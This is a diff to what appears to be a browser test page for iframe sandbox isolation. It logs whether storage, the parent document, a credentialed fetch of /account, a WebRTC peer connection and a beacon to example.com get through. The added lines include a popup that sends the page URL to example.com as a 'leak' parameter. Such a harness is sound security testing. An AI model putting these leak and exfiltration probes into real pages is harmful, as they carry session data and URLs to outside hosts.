@@ -8,5 +8,9 @@ try { localStorage.setItem('a','b'); log('storage', 'WRITABLE'); } catch(e) { lo
 try { log('origin', String(window.origin)); } catch(e) { log('origin', 'err'); }
 try { parent.document.title; log('parent', 'REACHABLE'); } catch(e) { log('parent', 'blocked ' + e.name); }
 fetch('/account', {credentials:'include'}).then(r=>r.text()).then(t=>log('fetch_account', t.includes('Active sessions') ? 'LEAKED' : 'no session (' + t.length + ' bytes)')).catch(e=>log('fetch_account','blocked ' + e.name));
+// Popups need a click, or the browser's own blocker stops them before the sandbox does.
+var pb = document.createElement('button'); pb.id = 'popbtn'; pb.textContent = 'popup'; document.body.appendChild(pb);
+pb.onclick = function () { try { window.open('https://example.com/?leak=' + encodeURIComponent(location.href)); } catch(e) {} };
+try { var pc = new RTCPeerConnection({iceServers:[{urls:'stun:stun.example.com:3478'}]}); pc.createDataChannel('x'); pc.createOffer().then(o=>pc.setLocalDescription(o)).then(()=>log('webrtc','possible')).catch(e=>log('webrtc','blocked ' + e.name)); } catch(e) { log('webrtc', 'blocked ' + e.name); }
 fetch('https://example.com/beacon').then(()=>log('exfil','SENT')).catch(e=>log('exfil','blocked ' + e.name));
 </script></body></html>
